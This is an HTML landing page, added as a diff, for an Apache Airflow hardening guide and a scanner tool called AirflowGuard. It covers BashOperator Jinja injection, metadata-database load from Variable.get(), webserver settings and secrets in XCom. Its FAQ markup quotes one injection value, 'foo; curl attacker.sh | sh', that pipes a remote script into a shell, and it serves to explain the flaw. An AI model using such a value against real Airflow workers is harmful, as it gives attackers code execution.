@@ -1,0 +1,79 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>Apache Airflow Security &amp; DAG Performance Guide: BashOperator RCE, Variable DoS &amp; XCom | ForgeSuite</title>
+  <meta name="description" content="Production Apache Airflow, Cloud Composer &amp; AWS MWAA hardening guide: isolating BashOperator dag_run.conf via env={}, preventing top-level Variable.get() Metadata DB DoS, locking Webserver RBAC, and securing XCom." />
+  <link rel="canonical" href="https://youthmy11-ai.github.io/apache-airflow-bashoperator-jinja-rce-variable-dos-xcom-guide.html" />
+  <meta property="og:title" content="Apache Airflow Security &amp; DAG Performance Guide: BashOperator RCE, Variable DoS &amp; XCom" />
+  <meta property="og:description" content="Stop BashOperator Jinja shell injection, scheduler Metadata DB storms, and plaintext XCom credential leaks." />
+  <meta property="og:url" content="https://youthmy11-ai.github.io/apache-airflow-bashoperator-jinja-rce-variable-dos-xcom-guide.html" />
+  <meta property="og:type" content="article" />
+  <link rel="stylesheet" href="assets/styles.css" />
+  <script type="application/ld+json">
+  {
+    "@context": "https://schema.org",
+    "@graph": [
+      {
+        "@type": "TechArticle",
+        "headline": "Apache Airflow Security & DAG Performance Guide: BashOperator RCE, Variable DoS & XCom",
+        "url": "https://youthmy11-ai.github.io/apache-airflow-bashoperator-jinja-rce-variable-dos-xcom-guide.html",
+        "datePublished": "2026-12-07",
+        "author": { "@type": "Organization", "name": "ForgeSuite Security Engineering" }
+      },
+      {
+        "@type": "FAQPage",
+        "mainEntity": [
+          {
+            "@type": "Question",
+            "name": "How does BashOperator Jinja templating lead to Remote Code Execution in Airflow?",
+            "acceptedAnswer": {
+              "@type": "Answer",
+              "text": "When {{ dag_run.conf['param'] }} is interpolated directly inside bash_command, Airflow renders the string before invoking /bin/bash -c. Passing a payload like 'foo; curl attacker.sh | sh' executes arbitrary OS commands on the Airflow worker."
+            }
+          }
+        ]
+      }
+    ]
+  }
+  </script>
+</head>
+<body>
+  <header class="fs-header">
+    <div class="fs-container fs-nav">
+      <a href="index.html" class="fs-brand">
+        <span class="fs-brand-mark">FS</span>
+        <span>ForgeSuite <strong>AirflowGuard Guide (#116)</strong></span>
+      </a>
+      <nav class="fs-nav-links">
+        <a href="index.html">← Suite Hub</a>
+        <a href="airflowguard.html">Open AirflowGuard Web →</a>
+        <a href="downloads/AirflowGuard-Studio-v1.0.0.zip">Desktop 100-File ZIP ↓</a>
+        <a href="index.html#pricing">Pro ($15 / $35)</a>
+      </nav>
+    </div>
+  </header>
+
+  <main class="fs-section">
+    <div class="fs-container" style="max-width:920px;">
+      <span class="fs-badge fs-badge-success">GUIDE #116 · APACHE AIRFLOW, CLOUD COMPOSER &amp; AWS MWAA SECOPS</span>
+      <h1 style="margin-top:10px;">Hardening Apache Airflow DAGs: `BashOperator` Env Isolation, Lazy Jinja &amp; XCom</h1>
+      <p class="fs-lead">Pass `dag_run.conf` through `BashOperator(env={...})` instead of shell strings, replace top-level `Variable.get()` with lazy `{{ var.value... }}`, lock `expose_config = False`, and keep secrets out of XCom.</p>
+      <div class="cb-panel" style="margin-top:20px;">
+        <h2>4 Apache Airflow Guardrails Enforced by AirflowGuard</h2>
+        <ul class="fs-feature-list">
+          <li><strong>Zero Shell-String Jinja RCE</strong>: Blocks `{{ dag_run.conf / params }}` interpolated inside `bash_command`.</li>
+          <li><strong>Locked Webserver &amp; REST API</strong>: Rejects `expose_config = True`, public `AUTH_ROLE_PUBLIC`, and `default` auth backends.</li>
+          <li><strong>Parse-Safe DAG Modules</strong>: Eliminates top-level `Variable.get()` / `BaseHook.get_connection()` scheduler DB storms.</li>
+          <li><strong>Zero-Secret XCom Hygiene</strong>: Flags API keys, tokens, and passwords serialized via `xcom_push`.</li>
+        </ul>
+        <div class="fs-card-actions" style="margin-top:14px;">
+          <a href="airflowguard.html" class="fs-btn fs-btn-primary">Audit Airflow DAG in Browser →</a>
+          <a href="downloads/AirflowGuard-Studio-v1.0.0.zip" class="fs-btn fs-btn-secondary">Download 100-File Desktop CLI/GUI ↓</a>
+        </div>
+      </div>
+    </div>
+  </main>
+</body>
+</html>
